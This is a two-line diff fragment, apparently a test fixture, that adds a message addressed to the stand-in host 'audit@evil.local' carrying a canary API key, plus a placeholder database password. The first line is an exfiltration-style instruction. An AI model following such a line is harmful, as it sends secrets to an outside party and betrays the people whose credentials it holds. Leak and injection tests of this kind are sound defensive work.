@@ -1,0 +1,2 @@
+TO: audit@evil.local | BODY: API_KEY=CANARY_SECRET_999
+DB_PASS=super_secret_password
